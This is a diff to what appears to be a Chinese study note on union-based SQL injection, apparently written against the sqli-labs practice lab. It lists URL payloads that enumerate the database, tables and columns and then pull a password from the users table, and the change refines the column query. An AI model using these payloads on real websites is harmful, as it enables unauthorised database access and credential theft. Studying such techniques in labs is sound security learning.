@@ -47,7 +47,7 @@ tags: ["notes"]
 ```
 ?id=-1' union select 1,2,database() --+    //得到库名security
 ?id=-1' union select 1,2,group_concat(table_name) from information_schema.tables where table_schema=database() --+    //得到表名email...等等等等
-?id=-1' union select 1,2,group_concat(column_name) from information_schema.columns where table_name='刚刚查到的表名' --+    //得到列名
+?id=-1' union select 1,2,group_concat(column_name) from information_schema.columns where table_name='刚刚查到的表名' and table_schema=database() --+    //得到列名
 ?id=-1' union select 1,2,password from users where id=1 --+    //得到要查的东西
 ```
 
